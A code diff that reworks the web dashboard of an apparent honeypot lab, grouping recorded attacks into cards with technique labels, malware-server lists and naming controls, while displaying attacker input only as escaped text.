@@ -73,60 +73,52 @@ button:disabled{background:var(--tile);color:var(--dim);border-color:var(--line)
 select,input,textarea{width:100%;min-height:var(--control-md);padding:8px 10px;font:14px/20px "JetBrains Mono",monospace;color:var(--ink);background:var(--well);border:1px solid var(--line-control);border-radius:0}
 textarea{min-height:76px;resize:vertical}label{font-size:14px;color:var(--dim);display:block;margin-bottom:4px}
 .lstats{display:grid;grid-template-columns:repeat(4,minmax(0,1fr));gap:8px}.lstats .k div{font-size:28px;line-height:1.2}
-.lab{display:grid;grid-template-columns:minmax(0,4fr) minmax(0,8fr);gap:16px;align-items:start}
-.q{display:block;width:100%;min-height:0;text-align:left;padding:12px;margin-bottom:8px;background:var(--tile);border:1px solid var(--line);font-weight:500}
-.q[aria-pressed=true]{border-color:var(--c);background:color-mix(in srgb,var(--c) 9%,var(--tile))}
-.q .top{display:flex;justify-content:space-between;font:600 12px/16px "JetBrains Mono",monospace;color:var(--dim)}.q .top b{color:var(--c)}
-.q .t{display:block;font-size:16px;line-height:1.3;margin:6px 0 4px}.q .why{display:block;font-size:13px;line-height:1.4;color:var(--dim)}
-.seq{display:flex;gap:3px;height:34px;margin:0 0 6px}.seq i{flex:1;background:var(--track);transition:background .25s}
-.seq.s{height:22px;margin:10px 0}
-.meta{font:13px/1.5 "JetBrains Mono",monospace;color:var(--dim);margin:0 0 14px}
-.step{display:grid;grid-template-columns:24px minmax(0,1fr) 210px;gap:12px;align-items:center;padding:10px 0;border-top:1px solid var(--line)}
-.step>b{font:600 13px "JetBrains Mono",monospace;color:var(--c,var(--dim))}
-.step code{font:14px/1.5 "JetBrains Mono",monospace;color:var(--code);white-space:pre-wrap;overflow-wrap:anywhere}
-.step select{border-color:var(--c,var(--line-control))}
+section.wrap,footer.wrap{padding-block:8px}header+section.wrap{padding-top:16px}
+[hidden]{display:none!important}
+button.sm{min-height:var(--control-sm);padding:0 12px;font-size:13px}
+.lbl{font-size:14px;color:var(--dim);margin:0 0 4px}
+.warn{margin:0;padding:10px 14px;border:1px solid var(--yellow);background:var(--tile);font-size:14px}.warn button{min-height:var(--control-sm);margin-left:8px}
+#toast{position:fixed;right:16px;bottom:16px;z-index:20;display:flex;gap:16px;align-items:center;background:var(--panel);border:1px solid var(--yellow);padding:12px 16px;max-width:min(420px,calc(100vw - 32px))}#toast b{display:block;font-size:16px;overflow-wrap:anywhere}#toast span{font-size:14px;color:var(--dim)}
+.act{display:flex;gap:8px;align-items:center;flex-wrap:wrap;margin-top:16px}.case>.act{margin-top:auto;padding-top:16px}.act .small{overflow-wrap:anywhere}
+/* one attack */
+.cases{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:12px}
+.case{display:flex;flex-direction:column;min-width:0;padding:16px;background:var(--tile);border:1px solid var(--line)}
+.case.open{grid-column:1/-1;border-color:var(--accent)}
+.case .top{display:flex;justify-content:space-between;gap:12px;font:600 13px/18px "JetBrains Mono",monospace;color:var(--dim)}.case .top b{color:var(--ink)}.case .top em{font-style:normal;color:var(--yellow);margin-right:8px}
+.case h3{font-size:19px;line-height:1.35;margin:10px 0 14px;text-wrap:pretty}
+.way{display:grid;grid-template-columns:repeat(5,minmax(0,1fr));gap:4px;margin:0 0 14px;padding:0;list-style:none}
+.way li{padding-top:7px;border-top:4px solid var(--track);font-size:12px;line-height:1.3;color:var(--dim)}.way .on{border-color:var(--c);color:var(--ink)}
+.facts{display:grid;grid-template-columns:110px minmax(0,1fr);gap:6px 12px;margin:0;font-size:14px}.facts dt{color:var(--dim)}.facts dd{margin:0;min-width:0;overflow-wrap:anywhere}
+.host{font:13px/1.6 "JetBrains Mono",monospace;color:var(--code)}.host b{font-weight:600;color:var(--amber)}.host.all b{color:var(--ink)}
+.name{display:flex;gap:8px;align-items:flex-end;flex-wrap:wrap;margin-top:16px}.name>div{flex:1 1 220px;min-width:0}
+/* its commands */
+.more{margin-top:18px;padding-top:16px;border-top:1px solid var(--line)}
+.pick{max-width:520px;margin:0 0 14px}
+.meta{font-size:14px;color:var(--dim);margin:0 0 10px;overflow-wrap:anywhere}
+.step{display:grid;grid-template-columns:28px minmax(0,1fr) 210px;gap:12px;align-items:start;padding:9px 0;border-top:1px solid var(--line)}
+.step>b{font:600 13px/21px "JetBrains Mono",monospace;color:var(--dim)}
+.step code{display:block;max-height:10.5em;overflow:auto;font:14px/1.5 "JetBrains Mono",monospace;color:var(--code);white-space:pre-wrap;overflow-wrap:anywhere}
+.tag{padding-left:10px;border-left:3px solid var(--c);font-size:14px;line-height:1.4}.tag .small{display:block}
 .diff{font:14px/1.6 "JetBrains Mono",monospace;margin:0 0 14px;background:var(--well);border:1px solid var(--line);padding:10px 12px;white-space:pre-wrap;overflow-wrap:anywhere}
 .diff .add{color:var(--green)}.diff .del{color:var(--red)}.diff .same{color:var(--dim)}
-.verd{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:8px;border:0;padding:0;margin:18px 0 14px}.verd legend{padding:0;margin-bottom:8px;font-weight:700;font-size:18px}
-.verd label{display:flex;gap:10px;align-items:center;min-height:44px;margin:0;padding:8px 12px;color:var(--ink);border:1px solid var(--line-control);background:var(--tile);cursor:pointer}.verd label:has(:checked){border-color:var(--accent)}
-.verd input{width:16px;min-height:16px;height:16px;accent-color:var(--accent);flex:none}
-.two{display:grid;grid-template-columns:1fr 1fr;gap:12px}.act{display:flex;gap:14px;align-items:center;flex-wrap:wrap;margin-top:14px}
-.cat{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:12px}.st{background:var(--tile);border:1px solid var(--line);padding:14px}
-.st h3{font-size:20px}.st p{margin:6px 0 0;font-size:14px;color:var(--dim)}.st .n{font:13px/1.6 "JetBrains Mono",monospace;color:var(--dim)}.st .n b{color:var(--ink)}
-.st.flash{border-color:var(--green);box-shadow:0 0 24px color-mix(in srgb,var(--green) 30%,#0000)}
-.done{padding:26px 0;max-width:60ch}.done h3{font-size:24px;margin-bottom:8px}.done p{margin:0 0 10px;color:var(--dim)}.done b{color:var(--ink)}
-#toast{position:fixed;right:16px;top:16px;z-index:20;background:var(--panel);border:1px solid var(--yellow);padding:12px 16px;max-width:min(360px,calc(100vw - 32px))}#toast[hidden]{display:none}#toast b{display:block;font-size:18px}#toast span{font-size:14px;color:var(--dim)}
-section.wrap,footer.wrap{padding-block:8px}header+section.wrap{padding-top:16px}
-.step .small{display:block;margin-top:2px}.step .small:empty{display:none}
-.lbl{font-size:14px;color:var(--dim);margin:0 0 4px}.notes{margin-top:12px}.find{max-width:420px;margin:0 0 14px}
-.warn{margin:0;padding:10px 14px;border:1px solid var(--yellow);background:var(--tile);font-size:14px}.warn button{min-height:var(--control-sm);margin-left:8px}
-.q .t{overflow-wrap:anywhere;display:-webkit-box;-webkit-box-orient:vertical;-webkit-line-clamp:3;overflow:hidden}
-.st{min-width:0}.st h3,.st p{overflow-wrap:anywhere}.st .nt{white-space:pre-line}.st a{color:var(--accent);font-size:14px}button.sm{min-height:var(--control-sm);padding:0 12px;font-size:13px}
-.done h3:focus{outline:none}.done h3{overflow-wrap:anywhere}
 /* decode */
 .bench{margin-top:8px}.bench .out{margin:0 0 8px;padding:10px;max-height:320px;overflow:auto;background:var(--well);border:1px solid var(--line);font:13px/1.5 "JetBrains Mono",monospace;color:var(--green);white-space:pre-wrap;overflow-wrap:anywhere}
 .bench .chain{margin:0 0 6px;font:12px "JetBrains Mono",monospace;color:var(--dim)}.tools{display:flex;flex-wrap:wrap;gap:8px;align-items:center;margin-bottom:8px}
 .xor{display:flex;align-items:center;gap:8px;margin:0}.xor span{min-width:88px;white-space:nowrap}.xor input{width:130px;min-height:var(--control-sm);padding:0;accent-color:var(--accent)}
-/* trace */
-#board{position:relative;min-height:380px;margin-bottom:16px;background:radial-gradient(circle at 1px 1px,var(--line) 1px,#0000 1.5px) 0 0/24px 24px,var(--tile);border:1px solid var(--line)}
-#board svg{position:absolute;inset:0;width:100%;height:100%}#board line{vector-effect:non-scaling-stroke;stroke-width:2;stroke:var(--green)}#board .tie{stroke:var(--dim);stroke-dasharray:3 5}#board .try{stroke:var(--yellow);stroke-dasharray:5 5}
-.node{position:absolute;transform:translate(-50%,-50%);width:210px;min-height:56px;padding:8px 12px;display:block;text-align:left;background:var(--panel)}
-.node b{display:block;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}.node span{font-size:12px;font-weight:500;color:var(--dim)}
-.node.strain{border-color:var(--violet)}.node.tied{border-color:var(--green)}.node[aria-pressed=true]{border-color:var(--yellow);background:color-mix(in srgb,var(--yellow) 10%,var(--panel))}
-#loose{display:flex;flex-wrap:wrap;gap:8px;max-height:148px;overflow-y:auto;margin-bottom:16px}
-.chip{min-height:var(--control-md);padding:0 12px;max-width:290px}.chip b{overflow:hidden;text-overflow:ellipsis;white-space:nowrap;font-weight:500}.chip span{font:12px "JetBrains Mono",monospace;color:var(--dim);white-space:nowrap}
-.sides{display:grid;grid-template-columns:1fr 1fr;gap:12px}.side{min-width:0;padding:12px;background:var(--well);border:1px solid var(--line)}.side h3{font-size:16px;margin-bottom:8px;overflow-wrap:anywhere}
-.ln{font:13px/1.9 "JetBrains Mono",monospace;color:var(--dim);overflow-wrap:anywhere;white-space:pre-wrap}.ln.dec{border-left:2px solid var(--green);padding-left:8px}.tag{color:var(--green);margin-right:8px}
+/* compare */
+.cmp{margin-top:18px}.sides{display:grid;grid-template-columns:1fr 1fr;gap:12px}.side{min-width:0;max-height:520px;overflow:auto;padding:12px;background:var(--well);border:1px solid var(--line)}.side h4{font-size:15px;margin:0 0 8px;overflow-wrap:anywhere}
+.ln{font:13px/1.9 "JetBrains Mono",monospace;color:var(--dim);overflow-wrap:anywhere;white-space:pre-wrap}.ln.dec{border-left:2px solid var(--green);padding-left:8px}.ln .dtag{color:var(--green);margin-right:8px}
 .fr{display:inline;min-height:0;padding:1px 3px;font:inherit;color:var(--code);background:none;border:1px solid #0000;border-radius:0;overflow-wrap:anywhere;text-align:left}.fr:hover{border-color:var(--accent);color:var(--ink)}.fr.hit{border-color:var(--green);color:var(--green)}
-.say{margin:0 0 10px;font-size:16px}.say.holds{color:var(--green)}.say.weak{color:var(--yellow)}
-#groups{display:grid;grid-template-columns:repeat(auto-fill,minmax(260px,1fr));gap:12px;margin-top:16px}#groups:empty{display:none}.grp{padding:12px;background:var(--tile);border:1px solid var(--green)}.grp p{margin:6px 0 0}.grp b{color:var(--ink)}
-@media(max-width:900px){#board{height:auto!important;min-height:0;display:grid;grid-template-columns:minmax(0,1fr);gap:8px;padding:8px}#board svg{display:none}.node{position:static;transform:none;width:auto}.sides{grid-template-columns:minmax(0,1fr)}}
-[hidden]{display:none!important}
-@media(max-width:900px){.lab,.cat{grid-template-columns:minmax(0,1fr)}}
-@media(max-width:600px){.lstats,.two{grid-template-columns:1fr 1fr}.two{grid-template-columns:1fr}.step{grid-template-columns:24px minmax(0,1fr)}.step>div{grid-column:2}.verd{grid-template-columns:1fr}.box.box>.sub>h2::after{width:60px}}
-.guide{display:flex;gap:10px;align-items:baseline;flex-wrap:wrap;margin:0 0 14px;padding:10px 12px;background:var(--well);border:1px solid var(--yellow);font-size:15px}
-.guide b{color:var(--yellow)}.guide span{flex:1 1 240px;min-width:0;overflow-wrap:anywhere}.guide button{min-height:var(--control-sm);padding:0 12px;font-size:13px}
-.what{margin-top:6px!important;line-height:1.4}.practice{display:flex;flex-wrap:wrap;gap:8px 12px;align-items:center;border-color:var(--violet)}.practice button{margin:0}.rowhead{margin:0 0 12px}
+.say{margin:0 0 10px;font-size:15px}.say.holds{color:var(--green)}.say.weak{color:var(--yellow)}
+/* servers, catalog */
+.srv{width:100%;border-collapse:collapse;font-size:14px}.srv th{text-align:left;font-weight:500;font-size:13px;color:var(--dim);padding:0 12px 6px 0}.srv td{padding:7px 12px 7px 0;border-top:1px solid var(--line);vertical-align:top;overflow-wrap:anywhere}.srv td:first-child{font:600 14px/21px "JetBrains Mono",monospace;color:var(--amber)}.srv td:last-child,.srv th:last-child{padding-right:0;text-align:right;white-space:nowrap}
+.seq{display:flex;gap:3px;height:20px;margin:10px 0}.seq i{flex:1;background:var(--track)}
+.find{max-width:420px;margin:0 0 14px}.nt{white-space:pre-line;font-size:14px;color:var(--dim);overflow-wrap:anywhere}.field{margin-top:12px}
+.case a{color:var(--accent);font-size:14px}
+summary{display:inline-flex;align-items:center;min-height:var(--control-md);padding:0 16px;font-weight:700;font-size:14px;background:var(--tile);border:1px solid var(--line-control);cursor:pointer;list-style:none}summary::-webkit-details-marker{display:none}summary:hover{border-color:var(--accent)}details[open]>summary{margin-bottom:14px}
+#rest{margin-top:12px}
+@media(max-width:900px){.cases,.sides{grid-template-columns:minmax(0,1fr)}}
+@media(max-width:600px){.lstats{grid-template-columns:1fr 1fr}.step{grid-template-columns:24px minmax(0,1fr)}.step .tag{grid-column:2}.way li{font-size:11px}.facts{grid-template-columns:minmax(0,1fr);gap:0}.facts dd{margin-bottom:8px}.srv .opt{display:none}.srv td:first-child{font-size:12px;white-space:nowrap}.box.box>.sub>h2::after{width:60px}}
 </style>
 </head>
 <body>
@@ -136,32 +128,32 @@ section.wrap,footer.wrap{padding-block:8px}header+section.wrap{padding-top:16px}
 </div></header>
 
 <section class="wrap"><div class="lstats">
-  <div class="k" style="--c:var(--yellow)"><p>To study</p><div id="nFinds">—</div></div>
-  <div class="k"><p>Strains named</p><div id="nStrains">—</div></div>
-  <div class="k" style="--c:var(--green)"><p>Seen again</p><div id="nAgain">—</div></div>
-  <div class="k" style="--c:var(--violet)"><p>Research XP</p><div id="nXP">—</div></div>
+  <div class="k" style="--c:var(--yellow)"><p>Worth a look</p><div id="nWorth">—</div></div>
+  <div class="k" style="--c:var(--amber)"><p>Malware servers</p><div id="nServers">—</div></div>
+  <div class="k" style="--c:var(--green)"><p>Return visits</p><div id="nAgain">—</div></div>
+  <div class="k"><p>Known attacks</p><div id="nStrains">—</div></div>
 </div></section>
 
 <section class="wrap" id="noteRow" hidden><p class="warn" id="note" role="status"></p></section>
 
-<section class="wrap" id="playRow" hidden><p class="warn practice" role="status">Practice case: everything here is invented. No XP, nothing is saved. <button type="button" id="leave">Back to the real finds</button></p></section>
-
-<section class="wrap"><div class="lab">
-  <div class="box"><div class="sub"><h2>New <em>finds</em></h2><span class="small">Unlike anything this server has seen</span></div><p class="rowhead"><button type="button" class="sm" id="play">Practice case</button></p><div id="queue"><p class="note">Loading…</p></div></div>
-  <div class="box"><div class="sub"><h2>Autopsy</h2></div><div class="guide" id="gAut"></div><div id="aut"></div></div>
+<section class="wrap"><div class="box"><div class="sub"><h2>Worth <em>a look</em></h2><span class="small">Attacks this server had never seen: they brought malware, left a way back in, or hit more than one trap. Latest first.</span></div>
+  <div class="cases" id="worth"><p class="note">Loading…</p></div><button type="button" id="rest" hidden></button>
 </div></section>
 
-<section class="wrap"><div class="box"><div class="sub"><h2>Trace</h2><span class="small">Find the fragment two attacks share. It is a solid clue, not proof of who they are: scripts get copied.</span></div>
-  <div class="guide" id="gTr"></div><div id="board"></div><div id="looseBox"><p class="lbl" id="looseN"></p><div id="loose"></div></div><div id="pair"></div><div id="groups"></div>
+<section class="wrap"><div class="box"><div class="sub"><h2>Malware <em>servers</em></h2><span class="small">Where the attacks above, and the ones you named, fetch their files. Block them in your firewall; do not open them.</span></div>
+  <div id="servers"></div>
 </div></section>
 
-<section class="wrap"><div class="box"><div class="sub"><h2>Strain <em>catalog</em></h2><span class="small">The bars are the attack, step by step. Same colors in the same order: likely the same tool.</span></div>
-  <div class="find"><label for="find">Search the catalog</label><input id="find" type="search" placeholder="Name, note, trap, technique or IP"></div>
-  <div class="cat" id="cat"></div>
-  <div class="legend" id="leg"></div>
+<section class="wrap"><div class="box"><div class="sub"><h2>Known <em>attacks</em></h2><span class="small">The ones you gave a name. When one comes back, it is counted here and does not ask for your attention again.</span></div>
+  <div class="find" id="findBox"><label for="find">Search</label><input id="find" type="search" placeholder="Name, note, trap, server or IP"></div>
+  <div class="cases" id="cat"></div>
 </div></section>
 
-<footer class="credit">Nothing here is ever run, sent back or shown on the public page.</footer>
+<section class="wrap" id="smallBox"><div class="box"><div class="sub"><h2>Small <em>stuff</em></h2><span class="small">New too, but nothing was downloaded and no way in was left: curious visitors and failed tries.</span></div>
+  <details><summary id="nSmall"></summary><div class="cases" id="small"></div></details>
+</div></section>
+
+<footer class="credit">Sentences come from fixed rules, not from an AI. Attacks are put together by what they share: a clue, not proof of who they are.<br>Nothing here is ever run, sent back or shown on the public page.</footer>
 <div id="toast" role="status" hidden></div>
 <script>
 // Everything shown here was typed by attackers: it goes in as text, never as HTML.
@@ -174,13 +166,13 @@ const el=(tag,props,...kids)=>{const e=document.createElement(tag);
   e.append(...kids.flat().filter(x=>x!=null&&x!==false));return e};
 // control, direction and invisible characters are spelled out: they can make a command look like another
 const vis=s=>String(s??'').replace(/[\u0000-\u0008\u000b-\u001f\u007f-\u009f\u00ad\u061c\u180e\u200b-\u200f\u2028-\u202e\u2060-\u206f\ufeff\ufff9-\ufffb]/g,c=>'\\u'+c.charCodeAt(0).toString(16).padStart(4,'0'));
-const PHASES=[['look','Look around','--blue'],['bring','Bring in and run','--amber'],['stay','Stay','--violet'],['hide','Hide','--red'],['profit','Profit','--green'],['other','Other','--dim']];
+const PHASES=[['look','Look around','--blue'],['bring','Bring in','--amber'],['stay','Stay','--violet'],['hide','Clean up','--red'],['profit','Profit','--green'],['other','Other','--dim']];
 const TRAP={ssh:'SSH',telnet:'Telnet',adb:'Android (ADB)',docker:'Docker',redis:'Redis',es:'Elasticsearch',eth:'Ethereum node',btc:'Bitcoin node',weblogic:'WebLogic',pulsar:'Pulsar',wp:'WordPress',ollama:'Ollama',vector:'Vector database',gateway:'AI gateway',aiop:'AIOps',smtp:'SMTP',pop3:'POP3',imap:'IMAP',ftp:'FTP',miss:'Web'};
 const trap=t=>TRAP[t]||vis(t);
-const CARD=['--yellow','--violet'];
 try{const c=localStorage.getItem('atlas-ice-accent');if(/^#[0-9a-f]{6}$/i.test(c||''))document.documentElement.style.setProperty('--accent',c)}catch{}
 
-let D=null,T={},cur='',view='find',shown='',edit='',drafts={},busy=false;
+
+let D=null,T={},F={}; // the last answer, techniques by id, finds by id
 
 const plural=(n,one,many)=>`${n} ${n===1?one:many}`;
 const dayOf=d=>d.toDateString();
@@ -189,15 +181,13 @@ const when=(s,time=true)=>{const d=new Date(s),n=new Date(),y=new Date();y.setDa
   const h=d.toLocaleTimeString('en-GB',{hour:'2-digit',minute:'2-digit'});
   const day=dayOf(d)===dayOf(n)?'today':dayOf(d)===dayOf(y)?'yesterday':d.toLocaleDateString('en-US',{month:'short',day:'numeric'});
   return time?`${day} ${h}`:day};
-const bars=(seq,small)=>el('div',{className:'seq'+(small?' s':''),role:'img','aria-label':seq.map(x=>x?T[x]?.name||x:'not tagged').join(', ')},
-  seq.map(x=>{const i=el('i');if(T[x])i.style.background=T[x].c;return i}));
+const WHAT={"escape": "Breaks out of a container to reach the real machine.", "sshkey": "Adds a key, so they can log in again without a password.", "lockout": "Changes a password to keep everyone else out.", "cron": "Reads, sets or removes what runs again and again on a timer.", "history": "Wipes the list of typed commands, to leave no trace.", "obfuscate": "Hides what it does by writing it in code.", "mine": "Uses your processor to earn cryptocurrency.", "creds": "Looks for passwords and keys saved in files.", "download": "Fetches a file from another server.", "delete": "Removes files, often to clean up or to hurt a rival.", "kill": "Closes programs, often malware left by someone else.", "firewall": "Reads or changes which connections are let in.", "unlock": "Lifts the protection from files, to change them.", "wipe": "Deletes containers or data.", "wallet": "Tries to send the money of the fake wallet to themselves.", "run": "Starts a script or a program, or makes it ready to start.", "hidden": "Uses names starting with a dot, which normal lists do not show.", "recon": "Asks what machine this is: system, processor, user.", "other": "No rule knows this step."};
 
 /* ---------- talking to the server ---------- */
 let loads=0;
 const load=async()=>{
   const mine=++loads;
-  if(play)D=structuredClone(play.data);
-  else try{
+  try{
     const r=await fetch('api/lab',{cache:'no-store'});
     if(!r.ok)throw 0;
     const j=await r.json();
@@ -205,175 +195,120 @@ const load=async()=>{
     D=j;
   }catch{
     if(mine!==loads)return;
-    note('The lab did not answer. What you typed is still here.',true);
-    if(!D)$('queue').replaceChildren(el('p',{className:'note'},'Nothing to show yet.'));
+    note('The lab did not answer. What you see may be old.',true);
+    if(!D)$('worth').replaceChildren(el('p',{className:'note'},'Nothing to show yet.'));
     return}
   T={};for(const t of D.techs)T[t.id]={...t,c:`var(${(PHASES.find(p=>p[0]===t.phase)||PHASES[5])[2]})`};
-  note(D.broken?'The lab file could not be read, so the lab started empty. The old file was kept next to it, with "broken" in its name.':D.dropped?`${plural(D.dropped,'find was','finds were')} left out today: too many at once. They can still turn up again.`:'');
+  F={};for(const f of D.finds)F[f.id]=f;
+  note(D.broken?'The lab file could not be read, so the lab started empty. The old file was kept next to it, with "broken" in its name.':D.dropped?`${plural(D.dropped,'attack was','attacks were')} left out today: too many at once. They can still turn up again.`:'');
   draw()};
 const note=(text,retry)=>{$('noteRow').hidden=!text;$('note').replaceChildren(text||'',...(retry?[' ',el('button',{type:'button',onclick:load},'Try again')]:[]))};
 const post=async(path,body)=>{
-  if(play)return structuredClone(play.answer(path,body));
   let r;
   try{r=await fetch(path,{method:'POST',headers:{'content-type':'application/json','X-Atlas':'1'},body:JSON.stringify(body)})}
-  catch{return{error:'Not saved: the server did not answer. Your work is still here.'}}
+  catch{return{error:'Not saved: the server did not answer.'}}
   let j={};try{j=await r.json()}catch{}
   if(r.status===409)return{gone:true,error:'Already closed, maybe in another tab.'};
   return r.ok?j:{error:'Not saved: '+(j.error||'error '+r.status)+'.'}};
 
 /* ---------- the page ---------- */
+const FEW=6;
+let all=false;
+const open=new Set(),naming=new Map(),picked={}; // attacks with their commands shown, names being typed, the script chosen in each
+const kept=new Map(); // what is on screen, by attack: a card is made again only when it changed
+const keep=(box,list,make)=>{
+  const nodes=list.map(([id,key,x])=>{
+    const old=kept.get(id);
+    if(old&&(old.key===key||old.node.contains(document.activeElement)&&naming.has(id)))return old.node; // never under someone's typing
+    const node=make(x);kept.set(id,{key,node});return node});
+  if(nodes.length!==box.children.length||nodes.some((n,i)=>n!==box.children[i])){
+    const had=document.activeElement,mark=box.contains(had)?[had.closest('[data-id]')?.dataset.id,had.dataset.b]:null;
+    box.replaceChildren(...nodes);
+    if(mark&&document.activeElement===document.body){
+      const back=had.isConnected?had:mark[1]&&[...box.querySelectorAll(`[data-b="${mark[1]}"]`)].find(b=>b.closest('[data-id]')?.dataset.id===mark[0]);
+      back?.focus({preventScroll:true})}}};
 const draw=()=>{
-  $('nFinds').textContent=D.finds.length;$('nStrains').textContent=D.strains.length;
-  $('nAgain').textContent=D.strains.reduce((n,s)=>n+s.seen,0);$('nXP').textContent=D.xp;
-  if(view==='find'&&!cur&&D.finds.length)cur=D.finds[0].id;
-  drawQueue();if(view==='find'&&shown!==cur)drawFind();
-  if(!edit)drawCat();
-  drawTrace();guide()};
+  const worth=D.cases.filter(c=>c.worth),small=D.cases.filter(c=>!c.worth);
+  $('nWorth').textContent=worth.length;$('nServers').textContent=D.servers.length;$('nStrains').textContent=D.strains.length;
+  $('nAgain').textContent=D.cases.reduce((n,c)=>n+c.visits-c.ids.length,0)+D.strains.reduce((n,s)=>n+s.seen,0);
+  const row=c=>[lead(c),JSON.stringify([c,open.has(lead(c)),naming.has(lead(c)),picked[lead(c)],c.ids.map(id=>F[id]?.decoded),new Date().toDateString()]),c];
+  if(worth.length)keep($('worth'),(all?worth:worth.slice(0,FEW)).map(row),caseCard);
+  else $('worth').replaceChildren(el('p',{className:'note'},'Nothing new worth your time. New attacks show up here by themselves, 30 minutes after they end.'));
+  $('rest').hidden=worth.length<=FEW;$('rest').textContent=all?'Show fewer':`Show ${worth.length-FEW} more`;
+  $('smallBox').hidden=!small.length;$('nSmall').textContent=`Show or hide ${plural(small.length,'attempt','attempts')}`;
+  keep($('small'),small.map(row),caseCard);
+  drawServers();drawCat()};
+$('rest').onclick=()=>{all=!all;draw();if(!all)$('worth').scrollIntoView()};
+// the oldest script gives an attack its place on the page: newer ones join it
+const lead=c=>c.ids[c.ids.length-1];
+const again=id=>{kept.delete(id);draw()};
 
-const drawQueue=()=>{
-  const had=document.activeElement?.dataset?.q;
-  $('queue').replaceChildren(...(D.finds.length?D.finds.map(f=>{
-    const b=el('button',{type:'button',className:'q',c:`var(${CARD[+(f.kind==='variant')]})`,onclick:()=>open(f.id)},
-      el('span',{className:'top'},el('b',{},f.kind==='variant'?'Variant':'New'),el('span',{},`${trap(f.trap)}, ${when(f.t)}`)),
-      el('span',{className:'t'},vis(f.title)),el('span',{className:'why'},vis(f.why)));
-    b.dataset.q=f.id;b.setAttribute('aria-pressed',String(view==='find'&&f.id===cur));return b})
-    :[el('p',{className:'note'},'Nothing left to study. New finds usually come in at 1 to 4 a day.')]));
-  if(had)document.querySelector(`[data-q="${had}"]`)?.focus()};
-const open=id=>{cur=id;view='find';drawQueue();drawFind();guide();if(innerWidth<=900)$('aut').parentElement.scrollIntoView()};
+const btn=(name,text,onclick,props)=>{const b=el('button',{type:'button',className:'sm',onclick,...props},text);b.dataset.b=name;return b};
+const hosts=list=>list.map(h=>el('div',{className:'host'+(h.shared?' all':'')},el('b',{},vis(h.host)+(h.ports?.length?':'+h.ports.map(vis).join(', '):'')),h.files.length?' '+h.files.map(vis).join(', '):'',h.shared?' (a service everybody uses)':''));
+const way=on=>el('ol',{className:'way','aria-label':'How far it got'},PHASES.slice(0,5).map(([id,n,c])=>{const i=el('li',{className:on.includes(id)?'on':'',c:`var(${c})`},n);if(!on.includes(id))i.setAttribute('aria-label',n+': no');return i}));
+const caseCard=c=>{
+  const id=lead(c),shown=open.has(id),box=el('article',{className:'case'+(shown?' open':'')}),hint=el('span',{className:'small',role:'status'});
+  box.dataset.id=id;
+  const back=c.visits-c.ids.length,rows=[];
+  if(c.hosts.length)rows.push(['Fetches from',hosts(c.hosts)]);
+  if(c.drops.length)rows.push(['Uploads to',el('span',{className:'host'},c.drops.map(vis).join(', '))]);
+  rows.push(['Came back',back?`${c.visits} visits from ${plural(c.ips,'address','addresses')}, since ${when(c.first,false)}`:'Not yet']);
+  if(c.ids.length>1)rows.push(['Same hands?',`${plural(c.ids.length,'script','scripts')} put together: ${c.why.join(', ')}`]);
+  if(c.strain)rows.push(['Looks like',[vis(c.strain.name),`: ${c.strain.why}`]]);
+  const send=async(path,body,then)=>{
+    for(const b of box.querySelectorAll('.act button,.name button'))b.disabled=true;
+    const r=await post(path,body);
+    if(r.error){for(const b of box.querySelectorAll('.act button,.name button'))b.disabled=false;hint.textContent=r.error;if(r.gone)load();return}
+    open.delete(id);naming.delete(id);kept.delete(id);then(r);await load();$('worth').querySelector('button')?.focus({preventScroll:true})};
+  const save=(name,into)=>send('api/lab/name',{ids:c.ids,name,into},r=>toast(vis(r.strain.name)+(into?' has one more script':' is now a known attack'),'The lab will recognise it when it comes back.'));
+  box.append(el('div',{className:'top'},el('b',{},c.traps.map(trap).join(' + ')),el('span',{},Date.now()-new Date(c.first)<864e5&&el('em',{},'New'),when(c.last))),
+    el('h3',{},c.say),way(c.path),
+    el('dl',{className:'facts'},rows.flatMap(([k,v])=>[el('dt',{},k),el('dd',{},v)])));
+  if(naming.has(id)){
+    const inp=el('input',{id:'n_'+id,maxLength:60,autocomplete:'off',placeholder:'Anything you will recognise in a month'});inp.value=naming.get(id);inp.oninput=()=>naming.set(id,inp.value);
+    const ok=()=>inp.value.trim()?save(inp.value):(hint.textContent='Give it a name first.',inp.focus()),stop=()=>{naming.delete(id);again(id);focusOn(id,'name')};
+    inp.onkeydown=e=>{if(e.key==='Enter')ok();if(e.key==='Escape')stop()};
+    box.append(el('div',{className:'name'},el('div',{},el('label',{htmlFor:'n_'+id},'Name this attack'),inp),el('button',{type:'button',className:'pri',onclick:ok},'Save'),el('button',{type:'button',onclick:stop},'Cancel')),el('div',{className:'act'},hint));
+  }else box.append(el('div',{className:'act'},
+    btn('open',shown?'Hide the commands':'Show the commands',()=>{shown?open.delete(id):open.add(id);again(id);focusOn(id,'open')},{'aria-expanded':String(shown)}),
+    c.strain&&btn('add',`Add to ${vis(c.strain.name)}`,()=>save('',c.strain.id)),
+    btn('name','Name it',()=>{naming.set(id,'');again(id);$('n_'+id).focus()}),
+    btn('no','Not interested',()=>send('api/lab/dismiss',{ids:c.ids},()=>toast('Dismissed','This will not show up again.',undo))),hint));
+  if(shown)box.append(inside(id,c.ids.map(x=>F[x]).filter(Boolean)));
+  return box};
+const focusOn=(id,b)=>document.querySelector(`[data-id="${id}"] [data-b="${b}"]`)?.focus({preventScroll:true});
+const undo=async()=>{const r=await post('api/lab/undo',{});toast(r.error?'Too late to undo':'It is back',r.error?'Something else was saved in the meantime.':'');load()};
 
-const options=()=>[el('option',{value:''},'Tag this step…'),...PHASES.map(([id,label])=>el('optgroup',{label},D.techs.filter(t=>t.phase===id).map(t=>el('option',{value:t.id},t.name))))];
-const drawFind=()=>{
-  const f=D.finds.find(x=>x.id===cur);shown=cur;
-  if(!f){shown=cur='';$('aut').replaceChildren(el('p',{className:'note'},'Pick a find to open it.'));return}
-  const d=drafts[f.id]??={tags:f.steps.map(()=>''),verdict:'',name:'',source:'',note:''};
-  const seq=el('div',{},bars(d.tags)),hint=el('span',{className:'small',role:'status'}),go=el('button',{type:'button',className:'pri'});
-  const check=()=>{
-    const left=d.tags.filter(x=>!x).length;
-    const why=!d.verdict?'Choose a verdict':d.verdict==='noise'?'':left?`Tag ${left} more ${left===1?'step':'steps'}`:d.verdict==='new'&&!d.name.trim()?'Give it a name':'';
-    go.disabled=!!why||busy;go.textContent={new:'Add to catalog',variant:'Save variant',noise:'Dismiss as noise'}[d.verdict]||'Save';
